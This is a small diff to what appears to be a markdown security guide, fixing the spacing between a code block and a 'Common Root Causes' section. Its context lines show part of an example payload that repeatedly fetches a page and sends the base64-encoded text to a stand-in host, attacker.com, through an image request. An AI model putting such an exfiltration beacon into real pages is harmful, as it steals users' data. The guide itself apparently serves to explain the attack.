@@ -211,7 +211,9 @@ setInterval(() => {
     .then(r => r.text())
     .then(t => new Image().src = "//attacker.com/?d=" + btoa(t));
 }, 1000);
-```---
+```
+
+---
 
 ## Common Root Causes
 
